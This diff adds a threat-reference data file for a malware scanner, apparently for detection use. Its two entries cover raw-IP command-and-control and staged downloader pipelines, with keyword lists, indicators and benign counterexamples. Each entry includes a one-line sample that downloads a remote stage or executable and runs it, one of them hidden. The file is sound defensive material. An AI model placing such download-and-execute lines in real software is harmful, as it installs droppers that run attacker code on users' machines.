@@ -1,0 +1,30 @@
+# ByteLab Threat Reference Module: Network & C2 Indicators
+# Inert documentation, behavioral indicators, pseudocode, and benign disambiguation.
+
+[ENTRY]
+ID=NET-001
+TITLE=Unencrypted / Raw IP Command-and-Control & Dynamic DNS
+CATEGORY=SUSPICIOUS_DOWNLOADER
+DEFAULT_SEVERITY=MEDIUM
+KEYWORDS=duckdns.org,no-ip,ddns.net,pastebin.com/raw,raw.githubusercontent,ngrok.io,trycloudflare.com,http://
+DESCRIPTION=Communicates with raw IPv4 endpoints, free dynamic DNS hosts, or raw paste/tunnel services to fetch commands, payloads, or external configuration without certificate pinning.
+INDICATORS=Hardcoded cleartext `http://<ip>:<port>` or raw paste URL piped into command/payload execution rather than documentation display.
+MALICIOUS_EXAMPLE=val cfg = URL("http://198.51.100.77:8080/stage2.txt").readText(); execCommand(cfg); // Inert pseudocode
+BENIGN_EXAMPLE=Developer tool fetching public GitHub release metadata over HTTPS (`https://api.github.com/repos/...`).
+LEGITIMATE_EXPLANATIONS=Self-hosted developer labs, local IoT LAN discovery (`192.168.x.x`), or official HTTPS REST APIs.
+RECOMMENDATION=Evaluate transport security (HTTPS vs HTTP) and inspect how fetched data is consumed (data display vs code/command execution).
+[/ENTRY]
+
+[ENTRY]
+ID=NET-002
+TITLE=Suspicious Downloader & Staged Dropper Pipeline
+CATEGORY=SUSPICIOUS_DOWNLOADER
+DEFAULT_SEVERITY=HIGH
+KEYWORDS=DownloadFile,DownloadData,WebClient,URLConnection,getInputStream,FileOutputStream,chmod +x,Process.Start,ShellExecute
+DESCRIPTION=Downloads an executable, script, or native binary into temporary storage and immediately executes it without cryptographic checksum or signature verification.
+INDICATORS=HTTP file download written directly to `.exe`/`.apk`/`.sh`/`.dll` followed immediately by `Process.Start`, `chmod +x`, or `Runtime.exec`.
+MALICIOUS_EXAMPLE=new WebClient().DownloadFile(url, tempExe); Process.Start(new ProcessStartInfo(tempExe) { WindowStyle = Hidden }); // Inert pseudocode
+BENIGN_EXAMPLE=Auto-updater verifying SHA-256 checksum and matching APK signing certificate before handing off to the OS installer.
+LEGITIMATE_EXPLANATIONS=Verified package managers or signed installers that enforce hash/signature checks and explicit user consent.
+RECOMMENDATION=Verify whether downloaded payloads undergo cryptographic hash and signature verification before execution or handoff.
+[/ENTRY]
